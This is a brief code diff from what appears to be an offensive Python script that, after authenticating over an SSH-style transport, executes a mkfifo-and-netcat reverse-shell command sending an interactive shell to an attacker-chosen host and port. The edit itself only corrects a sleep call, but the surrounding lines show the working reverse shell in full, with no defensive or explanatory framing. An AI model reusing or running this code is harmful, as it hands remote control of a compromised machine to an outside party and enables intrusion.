@@ -28,6 +28,6 @@ if not t.is_authenticated():
 rev = f"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {lhost} {lport} >/tmp/f"
 ch= t.open_session()
 ch.exec_command(rev)
-time_sleep(1)
+time.sleep(1)
 t.close()
 print("[+] sent")
